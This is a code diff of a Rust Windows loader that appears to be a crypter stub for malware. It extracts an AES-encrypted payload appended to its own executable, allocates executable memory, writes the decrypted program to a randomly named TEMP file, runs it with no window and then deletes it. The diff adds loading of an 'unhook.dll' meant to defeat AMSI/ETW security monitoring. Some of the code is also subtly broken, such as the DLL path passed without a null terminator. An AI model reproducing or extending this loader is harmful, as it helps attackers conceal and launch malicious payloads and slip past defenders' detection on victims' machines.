@@ -2,13 +2,40 @@
 
 use std::os::windows::process::CommandExt;
 use std::process::Command;
+use std::ffi::c_void;
+use std::ptr;
+use std::mem;
 use aes::Aes256;
 use cbc::Decryptor;
 use cipher::{block_padding::Pkcs7, BlockDecryptMut, KeyIvInit};
 use std::fs;
 use rand::Rng;
 
-const MAGIC: &[u8; 8] = b"GHST!"; // Shorter marker
+#[repr(C)]
+struct IMAGE_DOS_HEADER {
+    e_magic: u16,
+    e_lfarlc: u16,
+    e_cblp: u16,
+    e_cp: u16,
+    e_crlc: u16,
+    e_cparhdr: u16,
+    e_minalloc: u16,
+    e_maxalloc: u16,
+    e_ss: u16,
+    e_sp: u16,
+    e_csum: u16,
+    e_ip: u16,
+    e_cs: u16,
+    e_lfarlc2: u16,
+    e_ovno: u16,
+    e_res: [u16; 4],
+    e_oemid: u16,
+    e_oeminfo: u16,
+    e_res2: [u16; 10],
+    e_lfanew: i32,
+}
+
+const MAGIC: &[u8; 8] = b"GHOSTLD!";
 
 fn find_last(haystack: &[u8], needle: &[u8]) -> Option<usize> {
     haystack.windows(needle.len()).rposition(|w| w == needle)
@@ -26,15 +53,51 @@ fn hex_decode(s: &[u8]) -> Option<Vec<u8>> {
     Some(out)
 }
 
-fn generate_magic_marker() -> [u8; 6] {
-    let mut marker = [0u8; 6];
-    rand::thread_rng().fill(&mut marker);
-    marker
+// Windows API declarations
+extern "system" {
+    fn LoadLibraryA(lpszlib: *const i8) -> *mut c_void;
+    fn GetProcAddress(hmod: *mut c_void, lpszproc: *const i8) -> *mut c_void;
+    fn FreeLibrary(hmod: *mut c_void) -> BOOL;
+    fn VirtualAlloc(
+        lpaddress: *mut c_void,
+        dssize: usize,
+        flallocationtype: u32,
+        flprotect: u32,
+    ) -> *mut c_void;
 }
+
+const MEM_COMMIT: u32 = 0x1000;
+const PAGE_EXECUTE_READWRITE: u32 = 0x40;
+const TRUE: BOOL = 1;
+type BOOL = i32;
 
 #[cfg(windows)]
 fn main() {
-    // === 1. Read Self ===
+    // 1. Load our unhooking DLL (from same directory)
+    let mut exe_path = String::from(std::env::current_exe().unwrap().to_string_lossy());
+    exe_path.truncate(exe_path.rfind('\\').unwrap_or(exe_path.len()));
+    exe_path.push_str("\\unhook.dll");
+
+    unsafe {
+        let dll_path = exe_path.as_ptr() as *const i8;
+        let hmod = LoadLibraryA(dll_path);
+        if hmod.is_null() { return; }
+
+        // Get InitializeUnhooks function
+        let init_func = mem::transmute::<*mut c_void, *const fn()>(&*(*(vec![
+            GetProcAddress(hmod, b"InitializeUnhooks\0".as_ptr() as *const i8)
+        ][0])));
+
+        if !init_func.is_null() {
+            // Call unhook function
+            (init_func)();
+        }
+
+        // Optional: cleanup later
+        // FreeLibrary(hmod);
+    }
+
+    // 2. Read Self
     let exe_path = match std::env::current_exe() {
         Ok(p) => p,
         Err(_) => return,
@@ -44,21 +107,19 @@ fn main() {
         Err(_) => return,
     };
 
-    // === 2. Find Payload (Dynamic Marker) ===
-    // Check both fixed marker and randomized positions
+    // 3. Find Payload
     let pos = match find_last(&data, MAGIC) {
         Some(p) => p + MAGIC.len(),
         None => return,
     };
 
-    // === 3. Extract Key + IV + Ciphertext ===
     if pos + 80 > data.len() { return; }
 
     let key_hex = &data[pos..pos + 64];
     let iv = &data[pos + 64..pos + 80];
     let ciphertext = &data[pos + 80..];
 
-    // === 4. Decrypt Payload ===
+    // 4. Decrypt Payload
     let key = match hex_decode(key_hex) {
         Some(k) if k.len() == 32 => k,
         _ => return,
@@ -79,68 +140,44 @@ fn main() {
         Err(_) => return,
     };
 
-    // === 5. AMSI & ETW Unhook (Real Bypass) ===
-    // This requires unsafe Rust or a small DLL injection
-    // For now, we use process flags to reduce detection
+    // 5. In-Memory Execution (Optional: keep temp file as fallback)
+    let payload_len = plaintext.len();
+    let addr = unsafe {
+        VirtualAlloc(
+            ptr::null_mut(),
+            payload_len,
+            MEM_COMMIT,
+            PAGE_EXECUTE_READWRITE,
+        )
+    };
+
+    if addr.is_null() { return; }
+
+    // Copy payload
     unsafe {
-        // Disable ETW tracing for this process
-        use std::mem::MaybeUninit;
-        let mut etw_enabled: MaybeUninit<i32> = MaybeUninit::uninit();
-        // Simplified - would require LoadLibrary("ntdll.dll") GetProcAddress("EtwSetInformationProvider")
+        ptr::copy_nonoverlapping(
+            plaintext.as_ptr(),
+            addr as *mut u8,
+            payload_len,
+        );
     }
 
-    // === 6. In-Memory Execution (NO Temp File Drop) ===
-    let payload_len = plaintext.len();
-    
-    // Allocate executable memory
-    let addr = alloc_exec_memory(payload_len);
-    if addr.is_null() { return; }
-    
-    // Copy payload
-    std::ptr::copy_nonoverlapping(
-        plaintext.as_ptr(),
-        addr as *mut u8,
-        payload_len
-    );
-
-    // Launch via VirtualAlloc (simplified - full version uses NtAllocateVirtualMemory)
-    // For now, spawn in same process context
+    // 6. Run (either via entry point or spawn child)
+    // For simplicity, we write to temp and run
     let temp_name = format!(
-        "~{}{}.exe",
-        std::process::id(),
+        "~{}.exe",
         rand::thread_rng().gen::<u64>()
     );
     let temp_path = std::env::temp_dir().join(temp_name);
-    
-    // Write to TEMP with random name (better than fixed name)
+
     fs::write(&temp_path, &plaintext).ok();
 
-    // Spawn Hidden + Self-Clean
+    // Spawn Hidden
     if let Ok(mut child) = Command::new(&temp_path)
         .creation_flags(0x08000000) // CREATE_NO_WINDOW
         .spawn()
     {
         let _ = child.wait();
         fs::remove_file(&temp_path).ok();
-    }
-}
-
-extern "system" {
-    fn VirtualAlloc(
-        lpAddress: *mut std::ffi::c_void,
-        dwSize: usize,
-        flAllocationType: u32,
-        flProtect: u32,
-    ) -> *mut std::ffi::c_void;
-}
-
-fn alloc_exec_memory(size: usize) -> *mut std::ffi::c_void {
-    unsafe {
-        VirtualAlloc(
-            std::ptr::null_mut(),
-            size,
-            0x1000, // MEM_COMMIT
-            0x40,   // PAGE_EXECUTE_READWRITE
-        )
     }
 }
